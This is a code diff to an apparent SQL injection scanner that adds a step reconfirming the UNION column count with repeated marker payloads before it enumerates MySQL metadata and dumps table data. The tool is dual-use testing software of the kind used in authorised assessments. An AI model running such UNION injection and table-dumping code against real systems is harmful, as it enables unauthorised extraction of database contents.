@@ -1238,6 +1238,26 @@ def _decode_mysql_hex_list(raw: str, limit: int) -> tuple[str, ...]:
     return tuple(dict.fromkeys(values))
 
 
+def _verify_mysql_union_columns(
+    url: str, parameter: str, selected: str, context: SqlParameterContext, union_columns: int,
+    request: Callable[[str], ScannerObservation], report: Callable[[str, int, ScannerObservation], None],
+) -> None:
+    """Reconfirm a persisted UNION width with two independent marker responses."""
+    if not isinstance(union_columns, int) or isinstance(union_columns, bool) or not 1 <= union_columns <= MAX_UNION_COLUMNS:
+        raise ValueError("UNION column count is outside the supported bound.")
+    marker = _MARKER
+    payload = _mysql_metadata_union_value(selected, context, f"'{marker}'", union_columns)
+    observations = []
+    for repetition in (1, 2):
+        observation = request(_make_url(url, parameter, payload))
+        report(payload, repetition, observation)
+        observations.append(observation)
+    if not all(_union_marker_is_query_result(item, payload) for item in observations):
+        raise ValueError("Persisted UNION result shape did not pass repeatable worker-side verification.")
+    if observations[0].status_code != observations[1].status_code:
+        raise ValueError("UNION result shape responses were not consistent.")
+
+
 def enumerate_mysql_metadata(
     url: str, parameter: str, request: Callable[[str], ScannerObservation], *,
     union_columns: int | None = None, database_name: str | None = None,
@@ -1295,6 +1315,11 @@ def enumerate_mysql_metadata(
     if not isinstance(union_columns, int) or isinstance(union_columns, bool) or not 1 <= union_columns <= MAX_UNION_COLUMNS:
         raise ValueError("No repeatable UNION query result was verified; metadata enumeration is inconclusive.")
 
+    else:
+        _verify_mysql_union_columns(
+            url, parameter, selected, context, union_columns,
+            request, report,
+        )
     result_column = visible_columns[0]
 
     def run_query(label: str, marker: str, expression: str, repetition: int) -> str:
@@ -1430,6 +1455,8 @@ def dump_mysql_table_data(
                 "failure_reason": failure_reason[:240],
             })
 
+    if union_columns is not None:
+        _verify_mysql_union_columns(url, parameter, selected, context, union_columns, request, report)
     if union_columns is None:
         marker = _MARKER
         for count in range(1, MAX_UNION_COLUMNS + 1):
